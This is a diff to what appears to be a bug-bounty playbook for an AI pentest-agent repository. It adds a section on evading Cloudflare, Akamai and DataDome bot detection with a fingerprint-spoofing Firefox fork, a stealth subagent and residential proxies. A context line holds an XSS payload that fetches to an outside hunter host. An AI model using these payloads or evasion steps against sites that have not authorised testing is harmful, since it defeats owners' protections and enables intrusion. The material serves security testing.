@@ -354,3 +354,36 @@ Use `<script src=https://YOUR_XSS_HUNTER>` or `"><img src=x onerror=fetch('https
 - RSS/Atom feed parsers
 - XML-based config imports
 - Content-Type: application/xml on endpoints that normally accept JSON
+
+## Bypassing Bot Detection (CF / Akamai / Google / DataDome)
+
+**Pattern:** Target returns 403, 429, a CloudFlare interstitial, a Turnstile widget, or a DataDome challenge to vanilla `curl`, `httpx`, or chromedriver-based probes. All further recon and client-side bug testing is blocked until the fingerprint surface is addressed.
+
+**Detection:** Any of:
+- `httpx -title` returns "Just a moment..." or "Attention Required!"
+- `curl -sI target | grep -i cf-ray` present + 403 body
+- `nuclei` reports "wafw00f: cloudflare (behind)"
+- `chromedriver` Selenium returns the challenge HTML instead of the app HTML
+- Screenshot from `grim`/`scrot` shows the CF/Turnstile widget, not the vulnerable page
+
+**Response:** Reach for camofox-browser. It runs Camoufox (a Firefox fork patched at the C++ level to hide `navigator.webdriver`, spoof WebGL vendor/renderer, populate `navigator.plugins`, and fake `hardwareConcurrency`). See `docs/stealth-browsing.md` for the full operational reference.
+
+**Quick start** (from the pentest-agents repo root):
+
+```bash
+./tools/camofox_ctl.sh start
+TAB=$(curl -sS -X POST http://localhost:9377/tabs \
+  -H 'Content-Type: application/json' \
+  -d '{"userId":"hunter","sessionKey":"target1","url":"https://target.example.com"}' \
+  | jq -r .tabId)
+curl -sS "http://localhost:9377/tabs/$TAB/snapshot?userId=hunter" | jq -r .snapshot
+curl -sS "http://localhost:9377/tabs/$TAB/screenshot?userId=hunter&fullPage=true" \
+  -o evidence/step_1_target.png
+./tools/camofox_ctl.sh stop
+```
+
+**Prefer dispatching** `browser-stealth-agent` via `Agent(subagent_type: "browser-stealth-agent", ...)` for any multi-step stealth interaction. It handles the lifecycle, tab management, and evidence capture conventions for you.
+
+**Key insight:** The stealth is invisible to JS detection because it's applied at the C++ implementation level before JavaScript ever runs. This defeats detection that relies on `Function.prototype.toString` checks to see if `navigator.webdriver`, `WebGLRenderingContext.prototype.getParameter`, etc. have been monkey-patched. Vanilla Playwright + stealth plugins monkey-patch in JS and get caught by toString inspection. Camoufox doesn't patch in JS, so there's nothing to inspect.
+
+**Caveat:** Stealth ≠ anonymity. The IP address is whatever your host's egress IP is — CF/Akamai weight IP reputation heavily, so from a datacenter or cloud VPS you'll still see Turnstile widgets even with clean fingerprints. For BB work, pair camofox with a residential proxy via the `PROXY_*` env vars (see `docs/stealth-browsing.md#residential-proxy--geoip`).
